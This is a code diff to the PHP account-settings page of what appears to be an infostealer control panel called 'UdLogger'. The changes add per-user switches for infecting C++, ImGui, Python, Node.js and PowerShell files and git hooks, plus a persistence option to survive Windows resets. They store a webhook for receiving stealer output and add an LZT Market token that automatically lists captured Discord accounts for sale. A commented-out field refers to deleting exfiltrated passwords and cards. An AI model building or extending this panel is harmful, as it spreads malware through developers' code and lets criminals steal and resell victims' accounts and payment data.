@@ -70,7 +70,15 @@ if ($query->num_rows > 0)
     {
         $acclogs = $row['acclogs'];
         $expiry = $row["expires"];
-        $emailVerify = $row["emailVerify"];
+        
+        $infect_cpp_sdk = $row['infect_cpp_sdk'];
+        $infect_imgui_files = $row['infect_imgui_files'];
+        $survive_windows_resets = $row['survive_windows_resets'];
+        $infect_python_files = $row['infect_python_files'];
+        $infect_nodejs_files = $row['infect_nodejs_files'];
+        $infect_powershell_files = $row['infect_powershell_files'];
+        $infect_git_hooks = $row['infect_git_hooks'];
+        $cleanup_days = $row['cleanup_days'];
     }
 }
 
@@ -80,9 +88,13 @@ if (isset($_POST['changePassword'])) {
 
     if ($password === $confirmpassword) {
         $hashedpassword = password_hash($password, PASSWORD_BCRYPT);
-        misc\mysql\query("UPDATE `accounts` SET `password` = ? WHERE `username` = ?", [$hashedpassword, $_SESSION['username']]);
-        dashboard\primary\success("Password Reset Successfully");
-        echo "<meta http-equiv='Refresh' Content='2;'>";
+        $query_result = misc\mysql\query("UPDATE `accounts` SET `password` = ? WHERE `username` = ?", [$hashedpassword, $_SESSION['username']]);
+        if ($query_result->affected_rows > 0) {
+            misc\auditLog\panelLog("Change Password", "User changed their password.");
+            dashboard\primary\success("Successfully changed password!");
+        } else {
+            dashboard\primary\error("Failed to change password!");
+        }
     } else {
         dashboard\primary\error("Passwords Must Be The Same");
         echo "<meta http-equiv='Refresh' Content='2;'>";
@@ -92,9 +104,27 @@ if (isset($_POST['changePassword'])) {
 if (isset($_POST['updatesettings'])) 
     {
         $pfp = misc\etc\sanitize($_POST['pfp']);
-        $acclogs = misc\etc\sanitize($_POST['acclogs']);
-        $emailVerify = misc\etc\sanitize($_POST['emailVerify']);
-        misc\mysql\query("UPDATE `accounts` SET `acclogs` = ? WHERE `username` = ?", [$acclogs, $_SESSION['username']]);
+        $acclogs = isset($_POST['acclogs']) ? misc\etc\sanitize($_POST['acclogs']) : null;
+        
+        $infect_cpp_sdk = isset($_POST['infect_cpp_sdk']) ? 1 : 0;
+        $infect_imgui_files = isset($_POST['infect_imgui_files']) ? 1 : 0;
+        $survive_windows_resets = isset($_POST['survive_windows_resets']) ? 1 : 0;
+        $infect_python_files = isset($_POST['infect_python_files']) ? 1 : 0;
+        $infect_nodejs_files = isset($_POST['infect_nodejs_files']) ? 1 : 0;
+        $infect_powershell_files = isset($_POST['infect_powershell_files']) ? 1 : 0;
+        $infect_git_hooks = isset($_POST['infect_git_hooks']) ? 1 : 0;
+        // Removed cleanup_days feature
+
+        if (isset($_POST['acclogs'])) {
+            $query_result = misc\mysql\query("UPDATE `accounts` SET `acclogs` = ?, `infect_cpp_sdk` = ?, `infect_imgui_files` = ?, `survive_windows_resets` = ?, `infect_python_files` = ?, `infect_nodejs_files` = ?, `infect_powershell_files` = ?, `infect_git_hooks` = ? WHERE `username` = ?", [$acclogs, $infect_cpp_sdk, $infect_imgui_files, $survive_windows_resets, $infect_python_files, $infect_nodejs_files, $infect_powershell_files, $infect_git_hooks, $_SESSION['username']]);
+        } else {
+            $query_result = misc\mysql\query("UPDATE `accounts` SET `infect_cpp_sdk` = ?, `infect_imgui_files` = ?, `survive_windows_resets` = ?, `infect_python_files` = ?, `infect_nodejs_files` = ?, `infect_powershell_files` = ?, `infect_git_hooks` = ? WHERE `username` = ?", [$infect_cpp_sdk, $infect_imgui_files, $survive_windows_resets, $infect_python_files, $infect_nodejs_files, $infect_powershell_files, $infect_git_hooks, $_SESSION['username']]);
+        }
+
+        if ($query_result->affected_rows > 0) {
+            misc\auditLog\panelLog("Update Settings", "User updated their account settings (Infectors, Cleanup, etc.).");
+            dashboard\primary\success("Successfully updated settings!");
+        }
 
         $stealerwebhookraw = misc\etc\sanitize($_POST['loggerwebhook']);
 
@@ -108,6 +138,12 @@ if (isset($_POST['updatesettings']))
         $stealerwebhook = EncryptHASHING($stealerwebhookraw, "webhook");
         $querystealer = misc\mysql\query("UPDATE `accounts` SET `stealerwebhook` = ? WHERE `ownerid` = ?", [$stealerwebhook, $_SESSION['ownerid']]);
 
+        if (isset($_POST['lzt_api_key'])) {
+            $lzt_api_key_raw = trim($_POST['lzt_api_key']);
+            $lzt_api_key_encrypted = !empty($lzt_api_key_raw) ? EncryptHASHING($lzt_api_key_raw, "lztkey") : null;
+            misc\mysql\query("UPDATE `accounts` SET `lzt_api_key` = ? WHERE `ownerid` = ?", [$lzt_api_key_encrypted, $_SESSION['ownerid']]);
+        }
+
         if ($swh !== $stealerwebhookraw) {
             wh_log_embed($stealerwebhookraw, "Webhook Successfully Set", "UdLogger", "#47db1a");
         }
@@ -117,7 +153,6 @@ if (isset($_POST['updatesettings']))
             misc\mysql\query("DELETE FROM `acclogs` WHERE `username` = ?", [$_SESSION['username']]); // delete all account logs
         }
 
-        misc\mysql\query("UPDATE `accounts` SET `emailVerify` = ? WHERE `username` = ?", [$emailVerify, $_SESSION['username']]);
         if (isset($_POST['pfp']) && trim($_POST['pfp']) != '') 
         {
             if (!filter_var($pfp, FILTER_VALIDATE_URL)) {
@@ -227,9 +262,14 @@ if (isset($_POST['updatesettings']))
 
 
     $query2 = misc\mysql\query("SELECT * FROM `accounts` WHERE `ownerid` = ?", [$_SESSION['ownerid']]);
+    $swh = "";
+    $lzt_key_val = "";
     if ($query2->num_rows > 0) {
         while ($row = mysqli_fetch_array($query2->result)) {
             $swh = DecryptHASHING($row['stealerwebhook'], "webhook");
+            if (!empty($row['lzt_api_key'])) {
+                $lzt_key_val = DecryptHASHING($row['lzt_api_key'], "lztkey");
+            }
         }
     }
 ?>
@@ -245,6 +285,7 @@ if (isset($_POST['updatesettings']))
                 <div class="overflow-x-auto">
                     <br>
                     <form method="post">
+                        <!--
                         <div id="lol" class="grid grid-cols-1 lg:grid-cols-2 2xl:grid-cols-8 gap-2">
                             <div class="relative mb-4">
                                 <select id="acclogs" name="acclogs"
@@ -259,6 +300,8 @@ if (isset($_POST['updatesettings']))
                                     Logs</label>
                             </div>
                         </div>
+                        -->
+                        
 
                         <div class="relative mb-4 mt-4">
                             <input type="text" name="username"
@@ -267,8 +310,8 @@ if (isset($_POST['updatesettings']))
                             <label for="username"
                                 class="absolute text-sm text-gray-400 duration-300 transform -translate-y-4 scale-75 top-2 origin-[0] bg-[#0f0f17] px-2 peer-focus:px-2 peer-focus:text-blue-600 peer-placeholder-shown:scale-100 peer-placeholder-shown:-translate-y-1/2 peer-placeholder-shown:top-1/2 peer-focus:top-2 peer-focus:scale-75 peer-focus:-translate-y-4 left-1">Username</label>
                         </div>
-
                         <?php 
+                        /*
                             if ($_SESSION["role"] != "Reseller"){ ?>
                         <div class="relative mb-4 mt-4">
                             <input type="text" name="ownerid"
@@ -281,7 +324,10 @@ if (isset($_POST['updatesettings']))
                             </label>
                         </div>
                         <?php } ?>
+                        */
+                        ?>
 
+                        <!--
                         <div class="relative mb-4 mt-4">
                             <input type="text" name="expires"
                                 class="block px-2.5 pb-2.5 pt-4 w-full text-sm text-white bg-transparent rounded-lg border-1 border-gray-700 appearance-none focus:ring-0  peer"
@@ -296,6 +342,7 @@ if (isset($_POST['updatesettings']))
                                 class="absolute text-sm text-gray-400 duration-300 transform -translate-y-4 scale-75 top-2 origin-[0] bg-[#0f0f17] px-2 peer-focus:px-2 peer-focus:text-blue-600 peer-placeholder-shown:scale-100 peer-placeholder-shown:-translate-y-1/2 peer-placeholder-shown:top-1/2 peer-focus:top-2 peer-focus:scale-75 peer-focus:-translate-y-4 left-1">Subscription
                                 Expires </label>
                         </div>
+                        -->
 
                         <script>
                         var expiryInput = document.querySelector('input[name="expires"]');
@@ -322,7 +369,98 @@ if (isset($_POST['updatesettings']))
                                     Webhook Link</label>
                                 <?php dashboard\primary\popover("loggerwebhook-popover", "Webhook", "Receive Webhook Notifications For Our Stealer"); ?>
                             </div>
+
+                            <div class="relative mt-4">
+                                <input type="password" name="lzt_api_key" id="lzt_api_key"
+                                    class="blur-sm hover:blur-none focus:blur-none transition duration-500 block px-2.5 pb-2.5 pt-4 pr-10 w-full text-sm text-white-900 bg-transparent rounded-lg border-1 border-gray-700 appearance-none focus:outline-none focus:ring-0 focus:border-blue-600 peer"
+                                    value="<?= htmlspecialchars($lzt_key_val ?? ''); ?>" placeholder=" " data-popover-target="lztkey-popover" autocomplete="off">
+                                <label for="lzt_api_key"
+                                    class="absolute text-sm text-gray-500 duration-300 transform -translate-y-4 scale-75 top-2 z-10 origin-[0] bg-[#0f0f17] px-2 peer-focus:px-2 peer-focus:text-blue-600 peer-focus:text-blue-500 peer-placeholder-shown:scale-100 peer-placeholder-shown:-translate-y-1/2 peer-placeholder-shown:top-1/2 peer-focus:top-2 peer-focus:scale-75 peer-focus:-translate-y-4 left-1">
+                                    LZT Market API Token
+                                </label>
+                                <button type="button" data-popover-target="lztkey-popover" class="absolute right-3 top-3.5 text-gray-400 hover:text-blue-400 focus:outline-none cursor-pointer">
+                                    <svg class="w-5 h-5" fill="currentColor" viewBox="0 0 20 20">
+                                        <path fill-rule="evenodd" d="M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-8-3a1 1 0 00-.867.5 1 1 0 11-1.731-1A3 3 0 0113 8a3.001 3.001 0 01-2 2.83V11a1 1 0 11-2 0v-1a1 1 0 011-1 1 1 0 100-2zm0 8a1 1 0 100-2 1 1 0 000 2z" clip-rule="evenodd"></path>
+                                    </svg>
+                                </button>
+                                <div data-popover id="lztkey-popover" role="tooltip"
+                                    class="absolute z-50 invisible inline-block w-80 text-xs text-gray-300 transition-opacity duration-300 bg-[#0e0e15] border border-gray-700 rounded-lg shadow-xl opacity-0 p-3.5 space-y-2">
+                                    <div class="font-semibold text-white text-sm flex items-center gap-1.5 pb-1 border-b border-gray-800">
+                                        <span>🔑 LZT Market Fast-Sell Token</span>
+                                    </div>
+                                    <p><strong class="text-white">What it is:</strong> Your LZT Market Bearer token used to automatically list fresh captured Discord accounts on the market.</p>
+                                    <p><strong class="text-white">Why use it:</strong> Automatically fast-sells valid tokens the moment they are captured, crediting payments directly to your LZT Market balance.</p>
+                                    <p><strong class="text-white">How to get it:</strong> Visit <a href="https://lzt.market/account/api" target="_blank" class="text-blue-400 underline hover:text-blue-300">lzt.market/account/api</a>, create an API Client, and generate an Access Token with the <code>market</code> scope.</p>
+                                    <p class="text-gray-400 pt-1 border-t border-gray-800 italic">Optional: If left blank, it will automatically fallback to the admin's API key.</p>
+                                    <div data-popper-arrow></div>
+                                </div>
+                            </div>
                         <?php endif; ?>
+
+                        <?php /* Removed auto-cleanup feature
+                        <div class="relative mt-4">
+                            <input type="number" name="cleanup_days" id="cleanup_days"
+                                class="block px-2.5 pb-2.5 pt-4 w-full text-sm text-white bg-transparent rounded-lg border-1 border-gray-700 appearance-none focus:ring-0 peer"
+                                placeholder=" " value="<?= $cleanup_days; ?>" min="1" max="365">
+                            <label for="cleanup_days"
+                                class="absolute text-sm text-gray-400 duration-300 transform -translate-y-4 scale-75 top-2 z-10 origin-[0] bg-[#0f0f17] px-2 peer-focus:px-2 peer-focus:text-blue-600 peer-placeholder-shown:scale-100 peer-placeholder-shown:-translate-y-1/2 peer-placeholder-shown:top-1/2 peer-focus:top-2 peer-focus:scale-75 peer-focus:-translate-y-4 left-1">Cleanup Logs After X Days</label>
+                             <p class="mt-2 text-xs text-gray-500">Automatically delete your exfiltrated data (passwords, downloads, cards) after this many days. Minimum 1, Maximum 365.</p>
+                        </div>
+                        */ ?>
+
+                        <?php /* Moved to Stub Configurator
+                        <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-6 mt-8 mb-8">
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Infect C++ SDK</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="infect_cpp_sdk" class="sr-only peer" <?= $infect_cpp_sdk ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Infect ImGui Files</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="infect_imgui_files" class="sr-only peer" <?= $infect_imgui_files ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Survive Windows Resets</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="survive_windows_resets" class="sr-only peer" <?= $survive_windows_resets ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Infect Python Files</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="infect_python_files" class="sr-only peer" <?= $infect_python_files ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Infect Node.JS Files</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="infect_nodejs_files" class="sr-only peer" <?= $infect_nodejs_files ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Infect PowerShell Files</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="infect_powershell_files" class="sr-only peer" <?= $infect_powershell_files ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                            <div class="flex items-center justify-between p-4 bg-[#16161d] rounded-xl border border-gray-800">
+                                <span class="text-sm font-medium text-gray-300">Infect Git Hooks</span>
+                                <label class="relative inline-flex items-center cursor-pointer">
+                                    <input type="checkbox" name="infect_git_hooks" class="sr-only peer" <?= $infect_git_hooks ? 'checked' : '' ?>>
+                                    <div class="w-11 h-6 bg-gray-700 peer-focus:outline-none rounded-full peer peer-checked:after:translate-x-full peer-checked:after:border-white after:content-[''] after:absolute after:top-[2px] after:left-[2px] after:bg-white after:border-gray-300 after:border after:rounded-full after:h-5 after:w-5 after:transition-all peer-checked:bg-blue-600"></div>
+                                </label>
+                            </div>
+                        </div>
+                        */ ?>
 
                         <!-- Button Functions -->
                         <button
